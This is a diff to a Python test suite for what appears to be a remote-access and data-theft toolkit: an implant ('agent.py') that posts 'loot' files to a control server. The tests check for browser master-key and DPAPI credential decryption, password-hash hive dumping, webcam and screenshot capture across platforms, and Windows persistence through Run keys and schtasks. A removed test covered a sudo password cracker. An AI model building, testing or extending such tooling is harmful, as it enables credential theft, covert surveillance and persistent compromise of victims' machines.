@@ -161,6 +161,7 @@ class Smoke(unittest.TestCase):
     def test_psh_stub_guard(self):
         _, body, _ = req("GET", "/i.ps1", auth=False)
         self.assertIn("WindowsApps", body.decode())
+        self.assertIn("ReparsePoint", body.decode())
 
     def test_psh_marker_and_visible_errors(self):
         _, body, _ = req("GET", "/i.ps1", auth=False)
@@ -264,6 +265,14 @@ class Smoke(unittest.TestCase):
         self.assertEqual(st, 200)
         self.assertIn("evil.txt", hdrs["Content-Disposition"])
 
+    def test_loot_empty_file(self):
+        agent_post("s4", {"t": "hello", "info": {}})
+        agent_post("s4", {"t": "file", "fid": "f5", "name": "empty.bin", "i": 0,
+                          "d": "", "last": True, "size": 0})
+        st, body, _ = req("GET", "/api/loot/f5")
+        self.assertEqual(st, 200)
+        self.assertEqual(body, b"")
+
     def test_put_queue(self):
         agent_post("s1", {"t": "hello", "info": {}})
         st, _, _ = req("POST", "/api/put", b"abcdef",
@@ -289,6 +298,13 @@ class Static(unittest.TestCase):
         self.assertIn("def _mark", text)
         self.assertIn(".live", text)
 
+    def test_agent_marker_after_hello(self):
+        with open(os.path.join(ROOT, "agent.py"), encoding="utf-8") as f:
+            text = f.read()
+        hello = text.index('if post({"t": "hello"')
+        mark = text.index("_mark()")
+        self.assertLess(hello, mark)
+
     def test_agent_hello_retries(self):
         with open(os.path.join(ROOT, "agent.py"), encoding="utf-8") as f:
             text = f.read()
@@ -306,6 +322,12 @@ class Static(unittest.TestCase):
             text = f.read()
         self.assertIn("dQw4w9WgXcQ", text)
         self.assertIn("_dpapi", text)
+
+    def test_agent_per_browser_master_key(self):
+        with open(os.path.join(ROOT, "agent.py"), encoding="utf-8") as f:
+            text = f.read()
+        self.assertIn("_master_key_for", text)
+        self.assertIn("_profile_root", text)
 
     def test_agent_hash_hives(self):
         with open(os.path.join(ROOT, "agent.py"), encoding="utf-8") as f:
@@ -329,32 +351,30 @@ class Static(unittest.TestCase):
         with open(os.path.join(ROOT, "agent.py"), encoding="utf-8") as f:
             text = f.read()
         self.assertIn("run.vbs", text)
-        self.assertIn('start "" "%s" "%s"', text)
+        self.assertIn("WScript.Shell", text)
 
-    def test_agent_steal_capped(self):
+    def test_agent_screenshot_backends(self):
         with open(os.path.join(ROOT, "agent.py"), encoding="utf-8") as f:
             text = f.read()
-        self.assertIn("_add_capped", text)
-        self.assertIn("MAX_TAR", text)
+        self.assertIn("screencap", text)
+        self.assertIn("screencapture", text)
 
-    def test_agent_clip_windows(self):
+    def test_agent_cam_backends(self):
         with open(os.path.join(ROOT, "agent.py"), encoding="utf-8") as f:
             text = f.read()
-        self.assertIn("Set-Clipboard", text)
-        self.assertIn("Get-Clipboard", text)
-
-    def test_agent_cam_windows(self):
-        with open(os.path.join(ROOT, "agent.py"), encoding="utf-8") as f:
-            text = f.read()
+        self.assertIn("termux-camera-photo", text)
         self.assertIn("dshow", text)
-        self.assertIn("_dshow_dev", text)
 
-    def test_crackpassword_clean(self):
-        with open(os.path.join(ROOT, "crackpassword.py"), encoding="utf-8") as f:
+    def test_agent_persist_windows(self):
+        with open(os.path.join(ROOT, "agent.py"), encoding="utf-8") as f:
             text = f.read()
-        self.assertIn("def crack_sudo", text)
-        self.assertNotIn("run_command(", text)
-        self.assertNotIn("child.close\n", text)
+        self.assertIn("CurrentVersion\\\\Run", text)
+        self.assertIn("schtasks", text)
+
+    def test_agent_zero_byte_send(self):
+        with open(os.path.join(ROOT, "agent.py"), encoding="utf-8") as f:
+            text = f.read()
+        self.assertIn("if size == 0:", text)
 
 
 if __name__ == "__main__":
